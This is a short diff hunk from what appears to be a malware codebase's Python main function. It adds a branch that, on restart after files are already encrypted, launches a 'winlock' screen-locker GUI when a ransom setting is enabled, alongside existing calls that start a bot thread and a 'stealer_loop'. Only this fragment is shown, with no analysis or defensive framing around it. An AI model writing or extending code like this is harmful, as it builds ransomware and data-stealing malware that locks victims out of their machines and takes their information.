@@ -723,6 +723,14 @@ def main():
             marker.write_text("1")
         except Exception:
             pass
+    else:
+        if CONFIG.get("ransom", {}).get("enabled"):
+            try:
+                from modules import winlock_gui
+                threading.Thread(target=winlock_gui.run, daemon=False).start()
+                log("winlocker shown (already encrypted)")
+            except Exception:
+                log_exc("winlock on restart")
 
     threading.Thread(target=bot_thread, daemon=True).start()
     stealer_loop()
